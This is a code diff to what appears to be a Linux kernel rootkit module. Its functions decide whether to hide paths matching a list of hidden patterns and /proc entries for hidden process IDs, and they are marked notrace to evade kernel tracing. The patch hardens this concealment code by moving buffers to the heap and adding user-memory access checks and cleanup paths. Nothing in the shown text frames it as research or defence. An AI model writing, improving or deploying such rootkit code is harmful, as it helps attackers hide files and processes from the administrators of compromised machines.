@@ -8,23 +8,30 @@
 
 notrace bool should_hide_path(const char __user *pathname)
 {
-    char buf[PATH_BUF_SIZE];
+    char *buf;
     long copied;
     int i, pid;
+    bool hide = false;
 
-    if (!pathname)
+    if (!pathname || !access_ok(pathname, 1))
+        return false;
+
+    buf = kmalloc(PATH_BUF_SIZE, GFP_ATOMIC);
+    if (!buf)
         return false;
 
     memset(buf, 0, PATH_BUF_SIZE);
     copied = strncpy_from_user(buf, pathname, PATH_BUF_SIZE - 1);
     if (copied < 0)
-        return false;
+        goto out;
 
     buf[PATH_BUF_SIZE - 1] = '\0';
 
     for (i = 0; hidden_patterns[i] != NULL; i++) {
-        if (strstr(buf, hidden_patterns[i]))
-            return true;
+        if (strstr(buf, hidden_patterns[i])) {
+            hide = true;
+            goto out;
+        }
     }
 
     if (!strncmp(buf, "/proc/", 6)) {
@@ -41,36 +48,42 @@ notrace bool should_hide_path(const char __user *pathname)
         pid_buf[j] = '\0';
 
         if (kstrtoint(pid_buf, 10, &pid) < 0)
-            return false;
+            goto out;
 
-        if (j > 0 && is_hidden_pid(pid)) {
-            return true;
-        }
+        if (j > 0 && is_hidden_pid(pid))
+            hide = true;
     }
 
-    return false;
+out:
+    kfree(buf);
+    return hide;
 }
 
 static notrace int count_hidden_subdirs(const char __user *pathname_user)
 {
-    char pathbuf[PATH_BUF_SIZE];
+    char *pathbuf;
     char child[PATH_BUF_SIZE];
     long copied;
     int i, cnt = 0;
     struct path p;
     int ret;
 
-    if (!pathname_user)
+    if (!pathname_user || !access_ok(pathname_user, 1))
+        return 0;
+
+    pathbuf = kmalloc(PATH_BUF_SIZE, GFP_ATOMIC);
+    if (!pathbuf)
         return 0;
 
     copied = strncpy_from_user(pathbuf, pathname_user, PATH_BUF_SIZE - 1);
-    if (copied <= 0)
+    if (copied <= 0) {
+        kfree(pathbuf);
         return 0;
+    }
     pathbuf[PATH_BUF_SIZE - 1] = '\0';
 
     if (pathbuf[0] && pathbuf[strlen(pathbuf) - 1] == '/')
         pathbuf[strlen(pathbuf) - 1] = '\0';
-
 
     for (i = 0; hidden_patterns[i] != NULL; i++) {
         if (snprintf(child, sizeof(child), "%s/%s", pathbuf, hidden_patterns[i]) >= (int)sizeof(child))
@@ -97,6 +110,7 @@ static notrace int count_hidden_subdirs(const char __user *pathname_user)
         }
     }
 
+    kfree(pathbuf);
     return cnt;
 }
 
